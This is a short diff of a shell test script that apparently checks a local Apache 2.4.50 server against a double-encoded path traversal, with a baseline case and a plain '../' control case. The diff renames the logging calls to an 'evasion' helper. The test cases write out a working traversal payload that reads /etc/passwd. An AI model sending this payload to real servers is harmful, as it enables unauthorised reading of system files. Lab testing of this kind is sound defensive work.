@@ -19,10 +19,10 @@ ensure_apache
 
 CVE="/icons/.%%32%65/.%%32%65/.%%32%65/.%%32%65/.%%32%65/.%%32%65/.%%32%65/etc/passwd"
 
-echo "== 0. Baseline gate: plain single GET, no evasion, must leak =="
+evasion "0. Baseline gate: plain single GET, no evasion, must leak"
 plain_case baseline_plain_cve_leak "$CVE" yes
 
-echo "== 0b. Control: plain ../ traversal is blocked on vulnerable 2.4.50 =="
+evasion "0b. Control: plain ../ traversal is blocked on vulnerable 2.4.50"
 plain_case baseline_plain_dotdot_noleak "/icons/../../../../etc/passwd" no
 
 finish
